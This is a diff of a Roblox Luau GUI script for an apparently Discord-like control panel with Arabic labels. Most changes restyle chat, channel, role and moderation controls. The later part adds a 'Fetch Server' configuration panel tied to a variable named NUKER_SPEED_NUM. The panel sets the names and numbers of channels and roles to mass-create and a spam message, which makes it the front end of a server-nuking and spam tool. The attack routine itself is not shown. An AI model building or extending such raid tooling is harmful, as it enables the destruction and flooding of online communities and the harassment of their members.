+applySpinningStroke(ChatMessagesScroll, 1.5, false)
 do
 	local c = Instance.new("UICorner")
 	c.CornerRadius = UDim.new(0, 12)
@@ -1032,12 +1189,14 @@ ChatInputBox.Parent = ChatPanel
 styleBox(ChatInputBox, "اكتب رسالة...")
 
 local SendChatBtn = Instance.new("TextButton")
+SendChatBtn.Name = "SendChatBtn"
 SendChatBtn.Size = UDim2.new(0, 68, 0, 32)
 SendChatBtn.Position = UDim2.new(1, -73, 1, -38)
 SendChatBtn.Text = "إرسال"
 SendChatBtn.ZIndex = 7
 SendChatBtn.Parent = ChatPanel
-styleButton(SendChatBtn, Color3.fromRGB(195, 10, 55), 12)
+styleButton(SendChatBtn, Color3.fromRGB(78, 78, 86), 12)
+attachRightMouseEmoji(SendChatBtn)
 
 local EditChannelsTab = Instance.new("Frame")
 EditChannelsTab.Size = UDim2.new(1, 0, 1, 0)
@@ -1056,67 +1215,79 @@ NewChNameBox.Parent = CreateChCard
 styleBox(NewChNameBox, "اسم الروم الجديد")
 
 local PrivateChToggle = Instance.new("TextButton")
+PrivateChToggle.Name = "PrivateChToggle"
 PrivateChToggle.Size = UDim2.new(1, -16, 0, 28)
 PrivateChToggle.Position = UDim2.new(0, 8, 0, 46)
 PrivateChToggle.Text = "روم خاص: لا"
 PrivateChToggle.ZIndex = 7
 PrivateChToggle.Parent = CreateChCard
-styleButton(PrivateChToggle, Color3.fromRGB(160, 0, 45), 12)
+styleButton(PrivateChToggle, Color3.fromRGB(68, 68, 76), 12)
+attachRightMouseEmoji(PrivateChToggle)
 
 local SendMsgPermToggle = Instance.new("TextButton")
+SendMsgPermToggle.Name = "SendMsgPermToggle"
 SendMsgPermToggle.Size = UDim2.new(1, -16, 0, 28)
 SendMsgPermToggle.Position = UDim2.new(0, 8, 0, 78)
 SendMsgPermToggle.Text = "صلاحية الكتابة: مسموح"
 SendMsgPermToggle.ZIndex = 7
 SendMsgPermToggle.Parent = CreateChCard
-styleButton(SendMsgPermToggle, Color3.fromRGB(160, 0, 45), 12)
+styleButton(SendMsgPermToggle, Color3.fromRGB(68, 68, 76), 12)
+attachRightMouseEmoji(SendMsgPermToggle)
 
 local AttachPermToggle = Instance.new("TextButton")
+AttachPermToggle.Name = "AttachPermToggle"
 AttachPermToggle.Size = UDim2.new(1, -16, 0, 28)
 AttachPermToggle.Position = UDim2.new(0, 8, 0, 110)
 AttachPermToggle.Text = "صلاحية الصور والملفات: مسموح"
 AttachPermToggle.ZIndex = 7
 AttachPermToggle.Parent = CreateChCard
-styleButton(AttachPermToggle, Color3.fromRGB(160, 0, 45), 12)
+styleButton(AttachPermToggle, Color3.fromRGB(68, 68, 76), 12)
+attachRightMouseEmoji(AttachPermToggle)
 
 local EmbedPermToggle = Instance.new("TextButton")
+EmbedPermToggle.Name = "EmbedPermToggle"
 EmbedPermToggle.Size = UDim2.new(1, -16, 0, 28)
 EmbedPermToggle.Position = UDim2.new(0, 8, 0, 142)
 EmbedPermToggle.Text = "صلاحية الروابط والصور المضمنة: مسموح"
 EmbedPermToggle.ZIndex = 7
 EmbedPermToggle.Parent = CreateChCard
-styleButton(EmbedPermToggle, Color3.fromRGB(160, 0, 45), 11)
+styleButton(EmbedPermToggle, Color3.fromRGB(68, 68, 76), 11)
+attachRightMouseEmoji(EmbedPermToggle)
 
 local CreateChSubmitBtn = Instance.new("TextButton")
+CreateChSubmitBtn.Name = "CreateChSubmitBtn"
 CreateChSubmitBtn.Size = UDim2.new(1, -16, 0, 32)
 CreateChSubmitBtn.Position = UDim2.new(0, 8, 0, 176)
 CreateChSubmitBtn.Text = "إنشاء الروم"
 CreateChSubmitBtn.ZIndex = 7
 CreateChSubmitBtn.Parent = CreateChCard
-styleButton(CreateChSubmitBtn, Color3.fromRGB(205, 15, 60), 13)
+styleButton(CreateChSubmitBtn, Color3.fromRGB(84, 84, 92), 13)
+attachRightMouseEmoji(CreateChSubmitBtn)
 
 local EditChStatus = Instance.new("TextLabel")
 EditChStatus.Size = UDim2.new(1, -16, 0, 20)
 EditChStatus.Position = UDim2.new(0, 8, 1, -24)
 EditChStatus.BackgroundTransparency = 1
 EditChStatus.Text = ""
-EditChStatus.TextColor3 = Color3.fromRGB(255, 225, 235)
+EditChStatus.TextColor3 = Color3.fromRGB(255, 255, 255)
 EditChStatus.TextSize = 11
 EditChStatus.Font = Enum.Font.GothamBold
 EditChStatus.ZIndex = 7
 EditChStatus.Parent = CreateChCard
+applySpinningStroke(EditChStatus, 1.2, true)
 
 local ManageChListScroll = Instance.new("ScrollingFrame")
 ManageChListScroll.Size = UDim2.new(1, -304, 1, -8)
 ManageChListScroll.Position = UDim2.new(0, 300, 0, 4)
-ManageChListScroll.BackgroundColor3 = Color3.fromRGB(145, 0, 38)
+ManageChListScroll.BackgroundColor3 = Color3.fromRGB(56, 56, 62)
 ManageChListScroll.BorderSizePixel = 0
 ManageChListScroll.ScrollBarThickness = 3
-ManageChListScroll.ScrollBarImageColor3 = Color3.fromRGB(255, 130, 185)
+ManageChListScroll.ScrollBarImageColor3 = Color3.fromRGB(240, 240, 245)
 ManageChListScroll.CanvasSize = UDim2.new(0, 0, 0, 0)
 ManageChListScroll.AutomaticCanvasSize = Enum.AutomaticSize.Y
 ManageChListScroll.ZIndex = 6
 ManageChListScroll.Parent = EditChannelsTab
+applySpinningStroke(ManageChListScroll, 1.5, false)
 do
 	local c = Instance.new("UICorner")
 	c.CornerRadius = UDim.new(0, 12)
@@ -1138,14 +1309,15 @@ RolesViewTab.Parent = GuildSubBody
 local RolesListScroll = Instance.new("ScrollingFrame")
 RolesListScroll.Size = UDim2.new(0, 270, 1, -8)
 RolesListScroll.Position = UDim2.new(0, 4, 0, 4)
-RolesListScroll.BackgroundColor3 = Color3.fromRGB(145, 0, 38)
+RolesListScroll.BackgroundColor3 = Color3.fromRGB(56, 56, 62)
 RolesListScroll.BorderSizePixel = 0
 RolesListScroll.ScrollBarThickness = 3
-RolesListScroll.ScrollBarImageColor3 = Color3.fromRGB(255, 130, 185)
+RolesListScroll.ScrollBarImageColor3 = Color3.fromRGB(240, 240, 245)
 RolesListScroll.CanvasSize = UDim2.new(0, 0, 0, 0)
 RolesListScroll.AutomaticCanvasSize = Enum.AutomaticSize.Y
 RolesListScroll.ZIndex = 6
 RolesListScroll.Parent = RolesViewTab
+applySpinningStroke(RolesListScroll, 1.5, false)
 do
 	local c = Instance.new("UICorner")
 	c.CornerRadius = UDim.new(0, 12)
@@ -1170,6 +1342,7 @@ RoleMembersTitle.Font = Enum.Font.GothamBold
 RoleMembersTitle.TextXAlignment = Enum.TextXAlignment.Left
 RoleMembersTitle.ZIndex = 7
 RoleMembersTitle.Parent = RoleMembersCard
+applySpinningStroke(RoleMembersTitle, 1.2, true)
 
 local RoleMembersScroll = Instance.new("ScrollingFrame")
 RoleMembersScroll.Size = UDim2.new(1, -14, 1, -34)
@@ -1177,7 +1350,7 @@ RoleMembersScroll.Position = UDim2.new(0, 7, 0, 30)
 RoleMembersScroll.BackgroundTransparency = 1
 RoleMembersScroll.BorderSizePixel = 0
 RoleMembersScroll.ScrollBarThickness = 3
-RoleMembersScroll.ScrollBarImageColor3 = Color3.fromRGB(255, 130, 185)
+RoleMembersScroll.ScrollBarImageColor3 = Color3.fromRGB(240, 240, 245)
 RoleMembersScroll.CanvasSize = UDim2.new(0, 0, 0, 0)
 RoleMembersScroll.AutomaticCanvasSize = Enum.AutomaticSize.Y
 RoleMembersScroll.ZIndex = 7
@@ -1205,36 +1378,40 @@ NewRoleNameBox.Parent = CreateRoleCard
 styleBox(NewRoleNameBox, "اسم الرول الجديد")
 
 local CreateRoleBtn = Instance.new("TextButton")
+CreateRoleBtn.Name = "CreateRoleBtn"
 CreateRoleBtn.Size = UDim2.new(1, -16, 0, 36)
 CreateRoleBtn.Position = UDim2.new(0, 8, 0, 56)
 CreateRoleBtn.Text = "إنشاء رول"
 CreateRoleBtn.ZIndex = 7
 CreateRoleBtn.Parent = CreateRoleCard
-styleButton(CreateRoleBtn, Color3.fromRGB(200, 12, 58), 13)
+styleButton(CreateRoleBtn, Color3.fromRGB(78, 78, 86), 13)
+attachRightMouseEmoji(CreateRoleBtn)
 
 local EditRoleStatus = Instance.new("TextLabel")
 EditRoleStatus.Size = UDim2.new(1, -16, 0, 50)
 EditRoleStatus.Position = UDim2.new(0, 8, 0, 102)
 EditRoleStatus.BackgroundTransparency = 1
 EditRoleStatus.Text = ""
-EditRoleStatus.TextColor3 = Color3.fromRGB(255, 225, 235)
+EditRoleStatus.TextColor3 = Color3.fromRGB(255, 255, 255)
 EditRoleStatus.TextSize = 12
 EditRoleStatus.TextWrapped = true
 EditRoleStatus.Font = Enum.Font.GothamBold
 EditRoleStatus.ZIndex = 7
 EditRoleStatus.Parent = CreateRoleCard
+applySpinningStroke(EditRoleStatus, 1.2, true)
 
 local EditRolesListScroll = Instance.new("ScrollingFrame")
 EditRolesListScroll.Size = UDim2.new(0, 175, 1, -8)
 EditRolesListScroll.Position = UDim2.new(0, 244, 0, 4)
-EditRolesListScroll.BackgroundColor3 = Color3.fromRGB(145, 0, 38)
+EditRolesListScroll.BackgroundColor3 = Color3.fromRGB(56, 56, 62)
 EditRolesListScroll.BorderSizePixel = 0
 EditRolesListScroll.ScrollBarThickness = 3
-EditRolesListScroll.ScrollBarImageColor3 = Color3.fromRGB(255, 130, 185)
+EditRolesListScroll.ScrollBarImageColor3 = Color3.fromRGB(240, 240, 245)
 EditRolesListScroll.CanvasSize = UDim2.new(0, 0, 0, 0)
 EditRolesListScroll.AutomaticCanvasSize = Enum.AutomaticSize.Y
 EditRolesListScroll.ZIndex = 6
 EditRolesListScroll.Parent = EditRolesTab
+applySpinningStroke(EditRolesListScroll, 1.5, false)
 do
 	local c = Instance.new("UICorner")
 	c.CornerRadius = UDim.new(0, 12)
@@ -1258,6 +1435,7 @@ RoleRemoveTitle.TextSize = 12
 RoleRemoveTitle.Font = Enum.Font.GothamBold
 RoleRemoveTitle.ZIndex = 7
 RoleRemoveTitle.Parent = RoleRemoveMembersCard
+applySpinningStroke(RoleRemoveTitle, 1.2, true)
 
 local RoleRemoveScroll = Instance.new("ScrollingFrame")
 RoleRemoveScroll.Size = UDim2.new(1, -10, 1, -30)
@@ -1265,7 +1443,7 @@ RoleRemoveScroll.Position = UDim2.new(0, 5, 0, 26)
 RoleRemoveScroll.BackgroundTransparency = 1
 RoleRemoveScroll.BorderSizePixel = 0
 RoleRemoveScroll.ScrollBarThickness = 3
-RoleRemoveScroll.ScrollBarImageColor3 = Color3.fromRGB(255, 130, 185)
+RoleRemoveScroll.ScrollBarImageColor3 = Color3.fromRGB(240, 240, 245)
 RoleRemoveScroll.CanvasSize = UDim2.new(0, 0, 0, 0)
 RoleRemoveScroll.AutomaticCanvasSize = Enum.AutomaticSize.Y
 RoleRemoveScroll.ZIndex = 7
@@ -1293,14 +1471,15 @@ styleBox(MemberSearchBox, "بحث عن عضو (الاسم، اليوزر، ال�
 local MembersListScroll = Instance.new("ScrollingFrame")
 MembersListScroll.Size = UDim2.new(0, 285, 1, -40)
 MembersListScroll.Position = UDim2.new(0, 6, 0, 38)
-MembersListScroll.BackgroundColor3 = Color3.fromRGB(145, 0, 38)
+MembersListScroll.BackgroundColor3 = Color3.fromRGB(56, 56, 62)
 MembersListScroll.BorderSizePixel = 0
 MembersListScroll.ScrollBarThickness = 3
-MembersListScroll.ScrollBarImageColor3 = Color3.fromRGB(255, 130, 185)
+MembersListScroll.ScrollBarImageColor3 = Color3.fromRGB(240, 240, 245)
 MembersListScroll.CanvasSize = UDim2.new(0, 0, 0, 0)
 MembersListScroll.AutomaticCanvasSize = Enum.AutomaticSize.Y
 MembersListScroll.ZIndex = 6
 MembersListScroll.Parent = MembersTab
+applySpinningStroke(MembersListScroll, 1.5, false)
 do
 	local c = Instance.new("UICorner")
 	c.CornerRadius = UDim.new(0, 12)
@@ -1317,10 +1496,11 @@ local MemberProfileCard = createInnerCard(MembersTab, UDim2.new(1, -301, 1, -40)
 local ProfileAvatar = Instance.new("ImageLabel")
 ProfileAvatar.Size = UDim2.new(0, 54, 0, 54)
 ProfileAvatar.Position = UDim2.new(0, 8, 0, 8)
-ProfileAvatar.BackgroundColor3 = Color3.fromRGB(120, 0, 30)
+ProfileAvatar.BackgroundColor3 = Color3.fromRGB(52, 52, 58)
 ProfileAvatar.BorderSizePixel = 0
 ProfileAvatar.ZIndex = 7
 ProfileAvatar.Parent = MemberProfileCard
+applySpinningStroke(ProfileAvatar, 1.6, false)
 do
 	local c = Instance.new("UICorner")
 	c.CornerRadius = UDim.new(1, 0)
@@ -1331,7 +1511,7 @@ local ProfileNameLabel = Instance.new("TextLabel")
 ProfileNameLabel.Size = UDim2.new(1, -70, 0, 20)
 ProfileNameLabel.Position = UDim2.new(0, 68, 0, 8)
 ProfileNameLabel.BackgroundTransparency = 1
-ProfileNameLabel.Text = "اختر عضو"
+ProfileNameLabel.Text = "اختر عضواً"
 ProfileNameLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
 ProfileNameLabel.TextSize = 13
 ProfileNameLabel.Font = Enum.Font.GothamBold
@@ -1339,33 +1519,35 @@ ProfileNameLabel.TextXAlignment = Enum.TextXAlignment.Left
 ProfileNameLabel.TextTruncate = Enum.TextTruncate.AtEnd
 ProfileNameLabel.ZIndex = 7
 ProfileNameLabel.Parent = MemberProfileCard
+applySpinningStroke(ProfileNameLabel, 1.2, true)
 
 local ProfileSubLabel = Instance.new("TextLabel")
 ProfileSubLabel.Size = UDim2.new(1, -70, 0, 34)
 ProfileSubLabel.Position = UDim2.new(0, 68, 0, 28)
 ProfileSubLabel.BackgroundTransparency = 1
 ProfileSubLabel.Text = ""
-ProfileSubLabel.TextColor3 = Color3.fromRGB(255, 210, 225)
+ProfileSubLabel.TextColor3 = Color3.fromRGB(242, 242, 246)
 ProfileSubLabel.TextSize = 11
 ProfileSubLabel.TextWrapped = true
 ProfileSubLabel.Font = Enum.Font.GothamMedium
 ProfileSubLabel.TextXAlignment = Enum.TextXAlignment.Left
 ProfileSubLabel.ZIndex = 7
 ProfileSubLabel.Parent = MemberProfileCard
+applySpinningStroke(ProfileSubLabel, 1.2, true)
 
 local ProfileConnectionsLabel = Instance.new("TextLabel")
 ProfileConnectionsLabel.Size = UDim2.new(1, -16, 0, 38)
 ProfileConnectionsLabel.Position = UDim2.new(0, 8, 0, 66)
 ProfileConnectionsLabel.BackgroundTransparency = 1
 ProfileConnectionsLabel.Text = "الحسابات المرتبطة: -"
-ProfileConnectionsLabel.TextColor3 = Color3.fromRGB(255, 235, 240)
+ProfileConnectionsLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
 ProfileConnectionsLabel.TextSize = 11
 ProfileConnectionsLabel.TextWrapped = true
 ProfileConnectionsLabel.Font = Enum.Font.GothamSemibold
-ProfileSubLabel.TextXAlignment = Enum.TextXAlignment.Left
 ProfileConnectionsLabel.TextXAlignment = Enum.TextXAlignment.Left
 ProfileConnectionsLabel.ZIndex = 7
 ProfileConnectionsLabel.Parent = MemberProfileCard
+applySpinningStroke(ProfileConnectionsLabel, 1.2, true)
 
 local ActionDurationBox = Instance.new("TextBox")
 ActionDurationBox.Size = UDim2.new(1, -16, 0, 26)
@@ -1375,28 +1557,34 @@ ActionDurationBox.Parent = MemberProfileCard
 styleBox(ActionDurationBox, "المدة مثال: 1s , 1h , 1d , 1w , 1y")
 
 local TimeoutBtn = Instance.new("TextButton")
+TimeoutBtn.Name = "TimeoutBtn"
 TimeoutBtn.Size = UDim2.new(1, -16, 0, 26)
 TimeoutBtn.Position = UDim2.new(0, 8, 0, 138)
 TimeoutBtn.Text = "Timeout ⏰"
 TimeoutBtn.ZIndex = 7
 TimeoutBtn.Parent = MemberProfileCard
-styleButton(TimeoutBtn, Color3.fromRGB(185, 10, 52), 12)
+styleButton(TimeoutBtn, Color3.fromRGB(74, 74, 82), 12)
+attachRightMouseEmoji(TimeoutBtn)
 
 local KickBtn = Instance.new("TextButton")
+KickBtn.Name = "KickBtn"
 KickBtn.Size = UDim2.new(1, -16, 0, 26)
 KickBtn.Position = UDim2.new(0, 8, 0, 168)
 KickBtn.Text = "Kick 🚫"
 KickBtn.ZIndex = 7
 KickBtn.Parent = MemberProfileCard
-styleButton(KickBtn, Color3.fromRGB(195, 8, 55), 12)
+styleButton(KickBtn, Color3.fromRGB(78, 78, 86), 12)
+attachRightMouseEmoji(KickBtn)
 
 local BanBtn = Instance.new("TextButton")
+BanBtn.Name = "BanBtn"
 BanBtn.Size = UDim2.new(1, -16, 0, 26)
 BanBtn.Position = UDim2.new(0, 8, 0, 198)
-BanBtn.Text = "Ban 🚫"
+BanBtn.Text = "Ban ⛔️"
 BanBtn.ZIndex = 7
 BanBtn.Parent = MemberProfileCard
-styleButton(BanBtn, Color3.fromRGB(210, 5, 60), 12)
+styleButton(BanBtn, Color3.fromRGB(84, 84, 92), 12)
+attachRightMouseEmoji(BanBtn)
 
 local PunishedPage = Instance.new("Frame")
 PunishedPage.Size = UDim2.new(1, 0, 1, 0)
@@ -1413,7 +1601,7 @@ PunishedScroll.Position = UDim2.new(0, 8, 0, 8)
 PunishedScroll.BackgroundTransparency = 1
 PunishedScroll.BorderSizePixel = 0
 PunishedScroll.ScrollBarThickness = 4
-PunishedScroll.ScrollBarImageColor3 = Color3.fromRGB(255, 130, 185)
+PunishedScroll.ScrollBarImageColor3 = Color3.fromRGB(240, 240, 245)
 PunishedScroll.CanvasSize = UDim2.new(0, 0, 0, 0)
 PunishedScroll.AutomaticCanvasSize = Enum.AutomaticSize.Y
 PunishedScroll.ZIndex = 5
@@ -1435,7 +1623,7 @@ local FetchServerCard = Instance.new("Frame")
 FetchServerCard.Name = "FetchServerCard"
 FetchServerCard.Size = UDim2.new(1, -12, 1, -12)
 FetchServerCard.Position = UDim2.new(0, 6, 0, 6)
-FetchServerCard.BackgroundColor3 = Color3.fromRGB(212, 165, 20)
+FetchServerCard.BackgroundColor3 = Color3.fromRGB(58, 58, 64)
 FetchServerCard.BorderSizePixel = 0
 FetchServerCard.ClipsDescendants = true
 FetchServerCard.ZIndex = 4
@@ -1443,8 +1631,14 @@ FetchServerCard.Parent = FetchServerPage
 do
 	local g = Instance.new("UIGradient")
 	g.Color = ColorSequence.new({
-		ColorSequenceKeypoint.new(0, Color3.fromRGB(255, 215, 65)),
-		ColorSequenceKeypoint.new(1, Color3.fromRGB(165, 115, 8))
+		ColorSequenceKeypoint.new(0, Color3.fromRGB(82, 82, 88)),
+		ColorSequenceKeypoint.new(0.5, Color3.fromRGB(245, 245, 248)),
+		ColorSequenceKeypoint.new(1, Color3.fromRGB(54, 54, 60))
+	})
+	g.Transparency = NumberSequence.new({
+		NumberSequenceKeypoint.new(0, 0.12),
+		NumberSequenceKeypoint.new(0.5, 0.78),
+		NumberSequenceKeypoint.new(1, 0.14)
 	})
 	g.Rotation = 45
 	g.Parent = FetchServerCard
@@ -1453,73 +1647,204 @@ do
 	c.CornerRadius = UDim.new(0, 12)
 	c.Parent = FetchServerCard
 
-	local s = Instance.new("UIStroke")
-	s.Thickness = 2.5
-	s.Color = Color3.fromRGB(255, 223, 0)
-	s.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
-	s.Parent = FetchServerCard
+	applySpinningStroke(FetchServerCard, 2.2, false)
+	applyBackgroundWithFallback(FetchServerCard, 4)
 end
 
 local FetchTitleLabel = Instance.new("TextLabel")
-FetchTitleLabel.Size = UDim2.new(1, -24, 0, 32)
-FetchTitleLabel.Position = UDim2.new(0, 12, 0, 14)
+FetchTitleLabel.Size = UDim2.new(0.5, -16, 0, 26)
+FetchTitleLabel.Position = UDim2.new(0, 12, 0, 8)
 FetchTitleLabel.BackgroundTransparency = 1
 FetchTitleLabel.Text = "جلب السيرفر"
-FetchTitleLabel.TextColor3 = Color3.fromRGB(35, 22, 0)
-FetchTitleLabel.TextSize = 20
+FetchTitleLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+FetchTitleLabel.TextSize = 18
 FetchTitleLabel.Font = Enum.Font.GothamBold
+FetchTitleLabel.TextXAlignment = Enum.TextXAlignment.Left
 FetchTitleLabel.ZIndex = 5
 FetchTitleLabel.Parent = FetchServerCard
+applySpinningStroke(FetchTitleLabel, 1.3, true)
 
 local FetchServerInfoLabel = Instance.new("TextLabel")
-FetchServerInfoLabel.Size = UDim2.new(1, -24, 0, 26)
-FetchServerInfoLabel.Position = UDim2.new(0, 12, 0, 50)
+FetchServerInfoLabel.Size = UDim2.new(0.5, -16, 0, 22)
+FetchServerInfoLabel.Position = UDim2.new(0, 12, 0, 36)
 FetchServerInfoLabel.BackgroundTransparency = 1
 FetchServerInfoLabel.Text = "اختر سيرفراً من قائمة تحديد السيرفر"
-FetchServerInfoLabel.TextColor3 = Color3.fromRGB(45, 28, 0)
-FetchServerInfoLabel.TextSize = 13
+FetchServerInfoLabel.TextColor3 = Color3.fromRGB(242, 242, 246)
+FetchServerInfoLabel.TextSize = 12
 FetchServerInfoLabel.Font = Enum.Font.GothamBold
+FetchServerInfoLabel.TextXAlignment = Enum.TextXAlignment.Left
 FetchServerInfoLabel.TextTruncate = Enum.TextTruncate.AtEnd
 FetchServerInfoLabel.ZIndex = 5
 FetchServerInfoLabel.Parent = FetchServerCard
+applySpinningStroke(FetchServerInfoLabel, 1.2, true)
 
 local FetchActionBtn = Instance.new("TextButton")
 FetchActionBtn.Name = "FetchActionBtn"
-FetchActionBtn.Size = UDim2.new(0, 220, 0, 48)
-FetchActionBtn.Position = UDim2.new(0.5, -110, 0, 92)
+FetchActionBtn.Size = UDim2.new(0, 175, 0, 38)
+FetchActionBtn.Position = UDim2.new(0, 12, 0, 64)
 FetchActionBtn.Text = "جلب"
 FetchActionBtn.ZIndex = 6
 FetchActionBtn.Parent = FetchServerCard
 do
-	FetchActionBtn.BackgroundColor3 = Color3.fromRGB(45, 30, 0)
-	FetchActionBtn.TextColor3 = Color3.fromRGB(255, 223, 0)
-	FetchActionBtn.TextSize = 18
+	FetchActionBtn.BackgroundColor3 = Color3.fromRGB(76, 76, 84)
+	FetchActionBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+	FetchActionBtn.TextSize = 16
 	FetchActionBtn.Font = Enum.Font.GothamBold
 	FetchActionBtn.BorderSizePixel = 0
 	local c = Instance.new("UICorner")
 	c.CornerRadius = UDim.new(0, 12)
 	c.Parent = FetchActionBtn
-	local s = Instance.new("UIStroke")
-	s.Thickness = 2
-	s.Color = Color3.fromRGB(255, 223, 0)
-	s.Parent = FetchActionBtn
+	applySpinningStroke(FetchActionBtn, 1.8, false)
+	applySpinningStroke(FetchActionBtn, 1.2, true)
+	attachRightMouseEmoji(FetchActionBtn)
 end
 
 local FetchStatusLabel = Instance.new("TextLabel")
-FetchStatusLabel.Size = UDim2.new(1, -24, 0, 64)
-FetchStatusLabel.Position = UDim2.new(0, 12, 0, 152)
+FetchStatusLabel.Size = UDim2.new(0.5, -16, 0, 56)
+FetchStatusLabel.Position = UDim2.new(0, 12, 0, 110)
 FetchStatusLabel.BackgroundTransparency = 1
 FetchStatusLabel.Text = "السرعة: " .. tostring(NUKER_SPEED_NUM)
-FetchStatusLabel.TextColor3 = Color3.fromRGB(35, 22, 0)
-FetchStatusLabel.TextSize = 13
+FetchStatusLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+FetchStatusLabel.TextSize = 12
 FetchStatusLabel.TextWrapped = true
+FetchStatusLabel.TextXAlignment = Enum.TextXAlignment.Left
 FetchStatusLabel.Font = Enum.Font.GothamBold
 FetchStatusLabel.ZIndex = 5
 FetchStatusLabel.Parent = FetchServerCard
+applySpinningStroke(FetchStatusLabel, 1.2, true)
+
+local FetchConfigPanel = Instance.new("ScrollingFrame")
+FetchConfigPanel.Name = "FetchConfigPanel"
+FetchConfigPanel.Size = UDim2.new(0.5, -18, 1, -16)
+FetchConfigPanel.Position = UDim2.new(0.5, 6, 0, 8)
+FetchConfigPanel.BackgroundColor3 = Color3.fromRGB(48, 48, 54)
+FetchConfigPanel.BorderSizePixel = 0
+FetchConfigPanel.ScrollBarThickness = 3
+FetchConfigPanel.ScrollBarImageColor3 = Color3.fromRGB(240, 240, 245)
+FetchConfigPanel.CanvasSize = UDim2.new(0, 0, 0, 0)
+FetchConfigPanel.AutomaticCanvasSize = Enum.AutomaticSize.Y
+FetchConfigPanel.ZIndex = 5
+FetchConfigPanel.Parent = FetchServerCard
+applySpinningStroke(FetchConfigPanel, 1.6, false)
+do
+	local c = Instance.new("UICorner")
+	c.CornerRadius = UDim.new(0, 12)
+	c.Parent = FetchConfigPanel
+end
+
+local FetchConfigLayout = Instance.new("UIListLayout")
+FetchConfigLayout.Padding = UDim.new(0, 6)
+FetchConfigLayout.SortOrder = Enum.SortOrder.LayoutOrder
+FetchConfigLayout.Parent = FetchConfigPanel
+
+local FetchSpeedBox = Instance.new("TextBox")
+FetchSpeedBox.LayoutOrder = 1
+FetchSpeedBox.Size = UDim2.new(1, -12, 0, 30)
+FetchSpeedBox.Text = tostring(NUKER_SPEED_NUM)
+FetchSpeedBox.ZIndex = 6
+FetchSpeedBox.Parent = FetchConfigPanel
+styleBox(FetchSpeedBox, "السرعة")
+
+local FetchChNameBox = Instance.new("TextBox")
+FetchChNameBox.LayoutOrder = 2
+FetchChNameBox.Size = UDim2.new(1, -12, 0, 30)
+FetchChNameBox.Text = customFetchChannelName
+FetchChNameBox.ZIndex = 6
+FetchChNameBox.Parent = FetchConfigPanel
+styleBox(FetchChNameBox, "اسم الروم")
+
+local FetchRoleNameBox = Instance.new("TextBox")
+FetchRoleNameBox.LayoutOrder = 3
+FetchRoleNameBox.Size = UDim2.new(1, -12, 0, 30)
+FetchRoleNameBox.Text = customFetchRoleName
+FetchRoleNameBox.ZIndex = 6
+FetchConfigPanel.ChildAdded:Connect(function() end)
+FetchRoleNameBox.Parent = FetchConfigPanel
+styleBox(FetchRoleNameBox, "اسم الرول")
+
+local FetchChCountBox = Instance.new("TextBox")
+FetchChCountBox.LayoutOrder = 4
+FetchChCountBox.Size = UDim2.new(1, -12, 0, 30)
+FetchChCountBox.Text = tostring(customFetchChannelCount)
+FetchChCountBox.ZIndex = 6
+FetchChCountBox.Parent = FetchConfigPanel
+styleBox(FetchChCountBox, "عدد الرومات")
+
+local FetchRoleCountBox = Instance.new("TextBox")
+FetchRoleCountBox.LayoutOrder = 5
+FetchRoleCountBox.Size = UDim2.new(1, -12, 0, 30)
+FetchRoleCountBox.Text = tostring(customFetchRoleCount)
+FetchRoleCountBox.ZIndex = 6
+FetchRoleCountBox.Parent = FetchConfigPanel
+styleBox(FetchRoleCountBox, "عدد الرولات")
+
+local FetchSpamMsgBox = Instance.new("TextBox")
+FetchSpamMsgBox.LayoutOrder = 6
+FetchSpamMsgBox.Size = UDim2.new(1, -12, 0, 44)
+FetchSpamMsgBox.Text = customFetchSpamMessage
+FetchSpamMsgBox.TextWrapped = true
+FetchSpamMsgBox.ZIndex = 6
+FetchSpamMsgBox.Parent = FetchConfigPanel
+styleBox(FetchSpamMsgBox, "الرسالة")
+
+local ApplyFetchConfigBtn = Instance.new("TextButton")
+ApplyFetchConfigBtn.Name = "ApplyFetchConfigBtn"
+ApplyFetchConfigBtn.LayoutOrder = 7
+ApplyFetchConfigBtn.Size = UDim2.new(1, -12, 0, 32)
+ApplyFetchConfigBtn.Text = "حفظ الإعدادات"
+ApplyFetchConfigBtn.ZIndex = 6
+ApplyFetchConfigBtn.Parent = FetchConfigPanel
+styleButton(ApplyFetchConfigBtn, Color3.fromRGB(78, 78, 86), 12)
+attachRightMouseEmoji(ApplyFetchConfigBtn)
+
+local function syncFetchConfigValues()
+	local parsedSpeed = tonumber(string.gsub(FetchSpeedBox.Text or "", "%s+", ""))
+	if parsedSpeed and parsedSpeed > 0 then
+		NUKER_SPEED_NUM = parsedSpeed
+	end
+
+	local chTrim = string.gsub(FetchChNameBox.Text or "", "^%s*(.-)%s*$", "%1")
+	if chTrim ~= "" then
+		customFetchChannelName = chTrim
+	end
+
+	local rlTrim = string.gsub(FetchRoleNameBox.Text or "", "^%s*(.-)%s*$", "%1")
+	if rlTrim ~= "" then
+		customFetchRoleName = rlTrim
+	end
+
+	local chNum = tonumber(string.gsub(FetchChCountBox.Text or "", "%s+", ""))
+	if chNum and chNum > 0 then
+		customFetchChannelCount = math.floor(chNum)
+	end
+
+	local rlNum = tonumber(string.gsub(FetchRoleCountBox.Text or "", "%s+", ""))
+	if rlNum and rlNum > 0 then
+		customFetchRoleCount = math.floor(rlNum)
+	end
+
+	if FetchSpamMsgBox.Text and FetchSpamMsgBox.Text ~= "" then
+		customFetchSpamMessage = FetchSpamMsgBox.Text
+	end
+
+	FetchStatusLabel.Text = "السرعة: " .. tostring(NUKER_SPEED_NUM)
+end
+
+ApplyFetchConfigBtn.MouseButton1Click:Connect(function()
+	syncFetchConfigValues()
+	FetchStatusLabel.Text = "تم حفظ الإعدادات • السرعة: " .. tostring(NUKER_SPEED_NUM)
+end)
+
+FetchSpeedBox:GetPropertyChangedSignal("Text"):Connect(syncFetchConfigValues)
+FetchChNameBox:GetPropertyChangedSignal("Text"):Connect(syncFetchConfigValues)
+FetchRoleNameBox:GetPropertyChangedSignal("Text"):Connect(syncFetchConfigValues)
+FetchChCountBox:GetPropertyChangedSignal("Text"):Connect(syncFetchConfigValues)
+FetchRoleCountBox:GetPropertyChangedSignal("Text"):Connect(syncFetchConfigValues)
+FetchSpamMsgBox:GetPropertyChangedSignal("Text"):Connect(syncFetchConfigValues)
 
 local function clearList(container)
 	for _, child in ipairs(container:GetChildren()) do
-		if not child:IsA("UIListLayout") and not child:IsA("UICorner") then
